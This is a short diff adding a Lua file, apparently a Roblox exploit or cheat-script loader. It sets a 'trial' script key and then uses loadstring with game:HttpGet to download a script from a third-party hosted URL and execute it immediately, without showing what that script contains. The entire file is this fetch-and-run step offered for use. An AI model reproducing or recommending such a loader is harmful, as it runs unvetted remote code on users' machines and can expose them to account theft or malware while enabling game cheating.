@@ -1,0 +1,3 @@
+script_key = "trial"
+
+loadstring(game:HttpGet("https://api.getpolsec.com/scripts/hosted/9f5c34890d5c1addc18d675d3f431220bddac107c8749cf51ce88509e444f9da.lua"))()
